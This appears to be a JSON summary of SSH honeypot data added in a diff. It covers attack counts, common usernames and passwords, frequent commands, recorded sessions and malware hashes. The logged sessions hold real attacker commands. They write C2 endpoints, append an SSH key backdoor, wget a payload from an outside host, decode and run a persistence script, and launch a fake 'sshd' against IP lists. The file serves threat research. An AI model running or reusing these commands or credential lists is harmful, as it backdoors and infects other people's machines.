@@ -1,0 +1,628 @@
+{
+  "overview": {
+    "totalEvents": 252762,
+    "connections": 36245,
+    "uniqueAttackerIps": 1393,
+    "loginAttempts": 39512,
+    "successfulLogins": 9767,
+    "commandsTyped": 40421,
+    "downloadAttempts": 723,
+    "dataUpTo": "2026-12-28T08:33:49.106078Z"
+  },
+  "dailySeries": [
+    {
+      "date": "2026-12-17",
+      "connections": 197,
+      "commands": 685
+    },
+    {
+      "date": "2026-12-18",
+      "connections": 4380,
+      "commands": 4208
+    },
+    {
+      "date": "2026-12-19",
+      "connections": 875,
+      "commands": 3325
+    },
+    {
+      "date": "2026-12-20",
+      "connections": 2009,
+      "commands": 18974
+    },
+    {
+      "date": "2026-12-21",
+      "connections": 1485,
+      "commands": 11198
+    },
+    {
+      "date": "2026-12-22",
+      "connections": 6155,
+      "commands": 383
+    },
+    {
+      "date": "2026-12-23",
+      "connections": 5618,
+      "commands": 136
+    },
+    {
+      "date": "2026-12-24",
+      "connections": 3108,
+      "commands": 378
+    },
+    {
+      "date": "2026-12-25",
+      "connections": 3002,
+      "commands": 374
+    },
+    {
+      "date": "2026-12-26",
+      "connections": 4534,
+      "commands": 345
+    },
+    {
+      "date": "2026-12-27",
+      "connections": 4174,
+      "commands": 219
+    },
+    {
+      "date": "2026-12-28",
+      "connections": 708,
+      "commands": 196
+    }
+  ],
+  "topUsernames": [
+    {
+      "value": "root",
+      "count": 15628
+    },
+    {
+      "value": "admin",
+      "count": 3631
+    },
+    {
+      "value": "ubuntu",
+      "count": 793
+    },
+    {
+      "value": "user",
+      "count": 605
+    },
+    {
+      "value": "administrator",
+      "count": 526
+    },
+    {
+      "value": "claude",
+      "count": 358
+    },
+    {
+      "value": "deploy",
+      "count": 291
+    },
+    {
+      "value": "test",
+      "count": 272
+    },
+    {
+      "value": "debian",
+      "count": 180
+    },
+    {
+      "value": "user1",
+      "count": 165
+    }
+  ],
+  "topPasswords": [
+    {
+      "value": "123456",
+      "count": 1715
+    },
+    {
+      "value": "admin@123",
+      "count": 1693
+    },
+    {
+      "value": "123",
+      "count": 845
+    },
+    {
+      "value": "1234",
+      "count": 621
+    },
+    {
+      "value": "12345678",
+      "count": 411
+    },
+    {
+      "value": "password",
+      "count": 340
+    },
+    {
+      "value": "qwer1234",
+      "count": 316
+    },
+    {
+      "value": "root",
+      "count": 295
+    },
+    {
+      "value": "12345",
+      "count": 293
+    },
+    {
+      "value": "1",
+      "count": 276
+    }
+  ],
+  "topCredentialPairs": [
+    {
+      "value": "admin / admin@123",
+      "count": 1654
+    },
+    {
+      "value": "root / None",
+      "count": 145
+    },
+    {
+      "value": "Sujan / masGdokM1",
+      "count": 105
+    },
+    {
+      "value": "root / 123456",
+      "count": 84
+    },
+    {
+      "value": "root / admin",
+      "count": 81
+    },
+    {
+      "value": "admin / admins",
+      "count": 79
+    },
+    {
+      "value": "root / root",
+      "count": 76
+    },
+    {
+      "value": "admin / admin",
+      "count": 69
+    },
+    {
+      "value": "root / 1234",
+      "count": 67
+    },
+    {
+      "value": "root / 12345",
+      "count": 66
+    }
+  ],
+  "topCommands": [
+    {
+      "value": "uname -s -v -n -r -m",
+      "count": 6594
+    },
+    {
+      "value": " _filter_find_utility() {     _filter_name=$1;     shift;     if _filter_try \"$_filter_name\" \"$@\"; then return 0; fi;     _filter_resolved=$(which \"$_filter_name\" 2>/dev/null) || _filter_resolved=;   ",
+      "count": 1354
+    },
+    {
+      "value": "if IFS=' ' read -r _filter_pid _filter_rest < /proc/self/stat; then _filter_status_pid=NA; _filter_ns=NA; _filter_status_ok=0; if [ -r /proc/self/status ]; then _filter_status_ok=1; while IFS=: read -",
+      "count": 1352
+    },
+    {
+      "value": "v=outer; (v=inner; printf 'child=%s\\n' \"$v\"); printf 'parent=%s\\n' \"$v\"",
+      "count": 676
+    },
+    {
+      "value": "printf '%s\\n' 'a b;$()'",
+      "count": 676
+    },
+    {
+      "value": "export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:$PATH\nuname=$(uname -s -v -n -m 2>/dev/null || /bin/uname -s -v -n -m 2>/dev/null || /usr/bin/uname -s -v -n -m 2>/dev/null || ",
+      "count": 649
+    },
+    {
+      "value": "printf \"#!/bin/bash\\necho \\\"xxxxxx\\\"\\n\" > filter && chmod +x filter && ./filter && rm -rf filter",
+      "count": 649
+    },
+    {
+      "value": "#!/bin/bash\necho \"xxxxxx\"\n",
+      "count": 649
+    },
+    {
+      "value": "/bin/./uname -s -v -n -r -m",
+      "count": 228
+    },
+    {
+      "value": "/ip cloud print",
+      "count": 21
+    }
+  ],
+  "longestSessions": [
+    {
+      "session": "42c46260aea4",
+      "srcIp": "101.96.230.x",
+      "startTime": "2026-12-21T08:35:38.715255Z",
+      "durationMs": 371848,
+      "username": "root",
+      "password": "debian",
+      "loginSuccess": true,
+      "commands": []
+    },
+    {
+      "session": "a6a263206687",
+      "srcIp": "161.97.150.x",
+      "startTime": "2026-12-25T16:05:07.363874Z",
+      "durationMs": 308182,
+      "username": "ubuntu",
+      "password": "ubuntu",
+      "loginSuccess": true,
+      "commands": [
+        {
+          "timestamp": "2026-12-25T16:05:08.969369Z",
+          "input": "stty -echo 2>/dev/null; PS1=; PS2=; unset PROMPT_COMMAND 2>/dev/null"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:08.982058Z",
+          "input": "echo __SC''INIT1798214708898844118__"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:09.162174Z",
+          "input": "test -x /bin/sh; echo __HAS1798214709096813097__$?"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:09.347451Z",
+          "input": "/bin/sh -c 'mkdir -p /home/ubuntu/.sc-node 2>/dev/null; test -w /home/ubuntu/.sc-node'; echo __SC1798214709096805906__$?"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:09.354394Z",
+          "input": "mkdir -p /home/ubuntu/.sc-node 2>/dev/null; test -w /home/ubuntu/.sc-node"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:09.543495Z",
+          "input": "/bin/sh -c 'printf '\\''%s'\\'' '\\''{\"c2_endpoints\":[\"http://sd34gad53f.duckdns.org\",\"http://167.17.33.x\",\"http://206.245.152.x\"]}'\\'' > /home/ubuntu/.sc-node/config.json'; echo __SC1798214709473840770__$?"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:09.552466Z",
+          "input": "printf '%s' '{\"c2_endpoints\":[\"http://sd34gad53f.duckdns.org\",\"http://167.17.33.x\",\"http://206.245.152.x\"]}' > /home/ubuntu/.sc-node/config.json"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:09.736521Z",
+          "input": "/bin/sh -c 'test -s /home/ubuntu/.sc-node/config.json'; echo __SC1798214709670273006__$?"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:09.743428Z",
+          "input": "test -s /home/ubuntu/.sc-node/config.json"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:09.925236Z",
+          "input": "/bin/sh -c 'test -x /home/ubuntu/.sc-node/.sc-node'; echo __SC1798214709859210309__$?"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:09.931848Z",
+          "input": "test -x /home/ubuntu/.sc-node/.sc-node"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:10.113832Z",
+          "input": "/bin/sh -c 'mkdir /home/ubuntu/.ssh 2>/dev/null; chmod 700 /home/ubuntu/.ssh'; echo __SC1798214710046775486__$?"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:10.120502Z",
+          "input": "mkdir /home/ubuntu/.ssh 2>/dev/null; chmod 700 /home/ubuntu/.ssh"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:10.318965Z",
+          "input": "/bin/sh -c 'grep -q '\\''sc-c7ec7409c5d14f4f'\\'' /home/ubuntu/.ssh/authorized_keys 2>/dev/null || echo '\\''ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAINCUNxNlQg0josUjUEs5+2oW7pDcueE1CMCTPdlZBFPf sc-c7ec7409c5d14f4f'\\'' >> /home/ubuntu/.ssh/authorized_keys'; echo __SC1798214710246926585__$?"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:10.328185Z",
+          "input": "grep -q 'sc-c7ec7409c5d14f4f' /home/ubuntu/.ssh/authorized_keys 2>/dev/null || echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAINCUNxNlQg0josUjUEs5+2oW7pDcueE1CMCTPdlZBFPf sc-c7ec7409c5d14f4f' >> /home/ubuntu/.ssh/authorized_keys"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:10.520722Z",
+          "input": "/bin/sh -c 'wget -qO /home/ubuntu/.sc-node/.sc-node http://167.17.33.x/v1/node/node186 && chmod 700 /home/ubuntu/.sc-node/.sc-node'; echo __SC1798214710451906695__$?"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:10.527517Z",
+          "input": "wget -qO /home/ubuntu/.sc-node/.sc-node http://167.17.33.x/v1/node/node186 && chmod 700 /home/ubuntu/.sc-node/.sc-node"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:12.366471Z",
+          "input": "/bin/sh -c 'printf %s IyEvYmluL3NoCkQ9L2hvbWUvdWJ1bnR1Ly5zYy1ub2RlCk5SKCl7IFsgLWYgJEQvLnBpZCBdICYmIGtpbGwgLTAgJChjYXQgJEQvLnBpZCkgMj4vZGV2L251bGw7IH0KTlIgJiYgZXhpdCAwCnNldHNpZCAkRC8uc2Mtbm9kZSAtc3RhdGUgJEQgLXJwb3J0IDAgPC9kZXYvbnVsbCA+PiREL2xvZyAyPiYxICYgZWNobyAkISA+ICRELy5waWQK | base64 -d > /home/ubuntu/.sc-node/.sc-boot.sh; chmod 700 /home/ubuntu/.sc-node/.sc-boot.sh'; echo __SC1798214712289205179__$?"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:12.374489Z",
+          "input": "printf %s IyEvYmluL3NoCkQ9L2hvbWUvdWJ1bnR1Ly5zYy1ub2RlCk5SKCl7IFsgLWYgJEQvLnBpZCBdICYmIGtpbGwgLTAgJChjYXQgJEQvLnBpZCkgMj4vZGV2L251bGw7IH0KTlIgJiYgZXhpdCAwCnNldHNpZCAkRC8uc2Mtbm9kZSAtc3RhdGUgJEQgLXJwb3J0IDAgPC9kZXYvbnVsbCA+PiREL2xvZyAyPiYxICYgZWNobyAkISA+ICRELy5waWQK | base64 -d > /home/ubuntu/.sc-node/.sc-boot.sh; chmod 700 /home/ubuntu/.sc-node/.sc-boot.sh"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:12.737891Z",
+          "input": "/bin/sh -c '/home/ubuntu/.sc-node/.sc-boot.sh >/dev/null 2>&1 &'; echo __SC1798214712671448179__$?"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:12.744498Z",
+          "input": "/home/ubuntu/.sc-node/.sc-boot.sh >/dev/null 2>&1 &"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:12.750822Z",
+          "input": "#!/bin/sh\nD=/home/ubuntu/.sc-node\nNR(){ [ -f $D/.pid ] && kill -0 $(cat $D/.pid) 2>/dev/null; }\nNR && exit 0\nsetsid $D/.sc-node -state $D -rport 0 </dev/null >>$D/log 2>&1 & echo $! > $D/.pid\n"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:14.966669Z",
+          "input": "/bin/sh -c '[ -f /home/ubuntu/.sc-node/.pid ] && kill -0 `cat /home/ubuntu/.sc-node/.pid`'; echo __SC1798214714899168884__$?"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:14.973473Z",
+          "input": "[ -f /home/ubuntu/.sc-node/.pid ] && kill -0 `cat /home/ubuntu/.sc-node/.pid`"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:15.166230Z",
+          "input": "/bin/sh -c 'tail -3 /home/ubuntu/.sc-node/log 2>/dev/null'; echo __SC1798214715097222452__$?"
+        },
+        {
+          "timestamp": "2026-12-25T16:05:15.172822Z",
+          "input": "tail -3 /home/ubuntu/.sc-node/log 2>/dev/null"
+        }
+      ]
+    },
+    {
+      "session": "34d71e79be59",
+      "srcIp": "41.111.172.x",
+      "startTime": "2026-12-21T06:41:43.341553Z",
+      "durationMs": 186249,
+      "username": "root",
+      "password": "ubuntu",
+      "loginSuccess": true,
+      "commands": [
+        {
+          "timestamp": "2026-12-21T06:44:49.286863Z",
+          "input": "chmod +x ./.5940199004238609591/sshd;nohup ./.5940199004238609591/sshd 101.79.167.x 158.51.96.x 118.196.33.x 117.160.67.x 101.91.114.x 160.191.89.x 13.203.97.x 162.208.126.x 129.38.96.x 77.246.111.x 111.39.174.x 222.170.175.x 183.131.107.x 36.163.199.x 112.28.209.x 218.51.197.x 116.171.167.x 218.98.97.x 202.104.14.x 121.224.5.x 46.101.196.x 96.125.137.x 142.93.162.x 167.233.28.x 210.16.103.x 144.2.102.x 202.107.164.x 43.206.235.x 13.239.33.x 41.111.172.x 45.147.76.x 112.28.209.x 112.28.209.x 163.128.235.x 111.170.164.x 49.84.226.x 39.175.51.x 112.28.234.x 219.153.135.x 185.102.171.x 179.61.154.x 218.201.39.x 80.221.46.x 49.72.111.x 13.126.3.x 13.127.28.x 54.253.205.x 94.101.178.x 121.228.250.x 114.218.57.x 3.137.165.x &"
+        }
+      ]
+    },
+    {
+      "session": "51b348537fe0",
+      "srcIp": "27.0.135.x",
+      "startTime": "2026-12-18T14:38:33.441479Z",
+      "durationMs": 144586,
+      "username": "root",
+      "password": "ubuntu",
+      "loginSuccess": true,
+      "commands": [
+        {
+          "timestamp": "2026-12-18T14:40:57.811157Z",
+          "input": "chmod +x ./.3438680388306761927/sshd;nohup ./.3438680388306761927/sshd 120.48.124.x 218.51.197.x 39.91.167.x 159.203.108.x 101.36.228.x 34.143.191.x 194.124.211.x 203.189.196.x 16.176.17.x 49.72.111.x 185.215.229.x 89.126.211.x 180.101.149.x 27.0.135.x 163.128.235.x 45.234.176.x 188.166.211.x 51.15.19.x 163.53.90.x 220.168.118.x 117.89.254.x 182.43.19.x 180.76.57.x 162.241.29.x 154.211.13.x 13.205.40.x 180.129.222.x 103.161.16.x 115.238.249.x 217.144.53.x 46.101.196.x 180.163.65.x 45.55.30.x 43.226.36.x 175.100.126.x 121.224.5.x 177.74.153.x 120.48.7.x 42.51.37.x 103.139.101.x 1.119.195.x 116.171.167.x 115.190.225.x 41.93.28.x 175.6.158.x 118.122.147.x 77.246.111.x 45.118.144.x 121.228.250.x 45.136.7.x 202.107.164.x &"
+        }
+      ]
+    },
+    {
+      "session": "ffd2cedb3d40",
+      "srcIp": "117.50.195.x",
+      "startTime": "2026-12-19T01:02:47.999281Z",
+      "durationMs": 136313,
+      "username": "root",
+      "password": "ubuntu",
+      "loginSuccess": true,
+      "commands": [
+        {
+          "timestamp": "2026-12-19T01:05:04.074803Z",
+          "input": "chmod +x ./.4296455054037748456/sshd;nohup ./.4296455054037748456/sshd 36.111.41.x 154.211.13.x 185.130.50.x 111.67.19.x 123.117.154.x 112.53.123.x 106.75.166.x 103.161.16.x 192.140.185.x 123.117.155.x 49.115.217.x 175.6.158.x 212.112.96.x 161.129.211.x 167.233.28.x 116.171.167.x 180.163.65.x 148.72.168.x 2.189.130.x 158.51.96.x 203.186.60.x 159.89.207.x 165.232.148.x 80.249.147.x 202.107.164.x 188.166.211.x 36.163.199.x 106.13.167.x 183.62.159.x 49.84.226.x 191.252.210.x 175.4.52.x 222.167.207.x 218.29.176.x 202.134.23.x 103.166.226.x 51.195.222.x 172.245.43.x 27.129.144.x 47.116.12.x 180.129.222.x 140.206.107.x 96.125.137.x 3.88.41.x 27.0.135.x 144.123.78.x 220.182.61.x 205.185.126.x 124.174.77.x 150.241.245.x 161.33.182.x &"
+        }
+      ]
+    },
+    {
+      "session": "5349c7ff0d28",
+      "srcIp": "101.126.26.x",
+      "startTime": "2026-12-21T11:45:16.003468Z",
+      "durationMs": 120786,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "abe1b315b623",
+      "srcIp": "180.76.105.x",
+      "startTime": "2026-12-25T02:11:45.371399Z",
+      "durationMs": 120101,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "db44ebbc9901",
+      "srcIp": "118.126.65.x",
+      "startTime": "2026-12-25T03:05:03.049453Z",
+      "durationMs": 120101,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "80faaac5e787",
+      "srcIp": "180.76.188.x",
+      "startTime": "2026-12-25T03:57:00.936503Z",
+      "durationMs": 120098,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "f241c426133c",
+      "srcIp": "111.229.101.x",
+      "startTime": "2026-12-21T19:38:00.594397Z",
+      "durationMs": 120097,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "0586d5a09153",
+      "srcIp": "120.48.33.x",
+      "startTime": "2026-12-28T02:01:40.924744Z",
+      "durationMs": 120096,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "681077ab3d6a",
+      "srcIp": "180.76.179.x",
+      "startTime": "2026-12-22T23:56:09.895386Z",
+      "durationMs": 120096,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "f7b3d5eb3f12",
+      "srcIp": "182.118.64.x",
+      "startTime": "2026-12-21T12:50:45.759463Z",
+      "durationMs": 120095,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "1f64f48efad0",
+      "srcIp": "218.66.24.x",
+      "startTime": "2026-12-22T09:04:42.772436Z",
+      "durationMs": 120094,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "41a4bcbaee73",
+      "srcIp": "14.103.41.x",
+      "startTime": "2026-12-27T14:22:20.779059Z",
+      "durationMs": 120094,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "a2cf39aa2863",
+      "srcIp": "180.76.179.x",
+      "startTime": "2026-12-23T01:02:00.901636Z",
+      "durationMs": 120093,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "934908936cad",
+      "srcIp": "62.234.42.x",
+      "startTime": "2026-12-26T18:36:48.732760Z",
+      "durationMs": 120093,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "836d5111c7a2",
+      "srcIp": "14.103.117.x",
+      "startTime": "2026-12-24T15:44:49.375867Z",
+      "durationMs": 120092,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "75ef8b5e3e21",
+      "srcIp": "111.48.160.x",
+      "startTime": "2026-12-28T08:03:19.365047Z",
+      "durationMs": 120091,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    },
+    {
+      "session": "a689dfb99b23",
+      "srcIp": "180.76.179.x",
+      "startTime": "2026-12-22T23:11:21.966798Z",
+      "durationMs": 120091,
+      "username": null,
+      "password": null,
+      "loginSuccess": null,
+      "commands": []
+    }
+  ],
+  "beforeAfter": {
+    "before": {
+      "days": 5,
+      "connections": 8698,
+      "connectionsPerDay": 1740,
+      "loginSuccesses": 8010,
+      "loginFailures": 170,
+      "loginSuccessRatePct": 97.9,
+      "sessionsWithCommands": 7471,
+      "avgCommandsPerSession": 5.1,
+      "realDownloads": 0,
+      "fileUploads": 25
+    },
+    "after": {
+      "days": 8,
+      "connections": 27547,
+      "connectionsPerDay": 3443,
+      "loginSuccesses": 1757,
+      "loginFailures": 29575,
+      "loginSuccessRatePct": 5.6,
+      "sessionsWithCommands": 98,
+      "avgCommandsPerSession": 20.7,
+      "realDownloads": 1,
+      "fileUploads": 16
+    },
+    "cutoff": "2026-12-21T15:30"
+  },
+  "malwareSamples": [
+    {
+      "hash": "6001719093f9674e18bf0aa89dc3d814847039ce4028a28fef9b3e430e44cb2f",
+      "size": "8.06 MB",
+      "type": "ELF 64-bit (x86-64, statically linked, stripped)",
+      "detections": "18/64",
+      "category": "Trojan / miner / downloader (trojan.mgil)"
+    },
+    {
+      "hash": "94f2e4d8d4436874785cd14e6e6d403507b8750852f7f2040352069a75da4c00",
+      "size": "28.90 MB",
+      "type": "ELF 64-bit (x86-64, dynamically linked, stripped)",
+      "detections": "49/64",
+      "category": "Miner / trojan / PUA (miner.multiverze)"
+    },
+    {
+      "hash": "aa85190274311673a61039d434c6b30a0f694ce645a0340f0c11424d0eff8f87",
+      "size": "608 KB",
+      "type": "ELF 64-bit (x86-64, dynamically linked)",
+      "detections": "41/65",
+      "category": "Flagged, no vendor consensus (static analysis found no malicious behavior)"
+    },
+    {
+      "hash": "e374a7ad447d2cf791ecae122894a51ba723901ea132e7fa16cd47c44e4a1769",
+      "size": "512 B",
+      "type": "ELF 64-bit (x86-64, statically linked, stripped)",
+      "detections": "0 detections",
+      "category": "Undetected"
+    },
+    {
+      "hash": "f74a8b06db4f8f48f4a19ea5c01bade2a0dfb9290c4ed04a3f1a3eaa298a843d",
+      "size": "348 B",
+      "type": "ELF 32-bit (Intel 80386, statically linked, stripped)",
+      "detections": "0 detections",
+      "category": "Undetected"
+    }
+  ]
+}
